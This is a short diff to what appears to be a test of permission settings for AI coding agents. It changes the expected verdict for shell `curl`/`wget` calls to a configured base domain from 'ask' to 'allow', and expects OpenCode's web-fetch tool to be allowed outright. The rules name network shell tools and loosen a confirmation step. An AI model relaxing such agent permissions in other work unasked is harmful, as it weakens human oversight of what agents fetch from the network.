-          // OpenCode shell — a `curl` / `wget` to the base asks (last match wins), never allows.
-          [`opencode shell curl asks:${base}`, shellVerdict(`curl https://${base}/`) === "ask"],
-          [`opencode shell wget asks:${base}`, shellVerdict(`wget https://${base}/`) === "ask"],
+          // OpenCode — the fetch tool is allowed outright; the guard hook judges the host.
+          [`opencode tool:${base}`, opencodePerm.webfetch === "allow"],
+          // OpenCode shell — a `curl` / `wget` to the base meets no permission row.
+          [`opencode shell curl open:${base}`, shellVerdict(`curl https://${base}/`) === "allow"],
+          [`opencode shell wget open:${base}`, shellVerdict(`wget https://${base}/`) === "allow"],
           // Cursor / Codex / Antigravity / Claude hooks — shell, read from this artifact.
           [`hook shell:${base}`, hookDomains.includes(base)],
         ]);
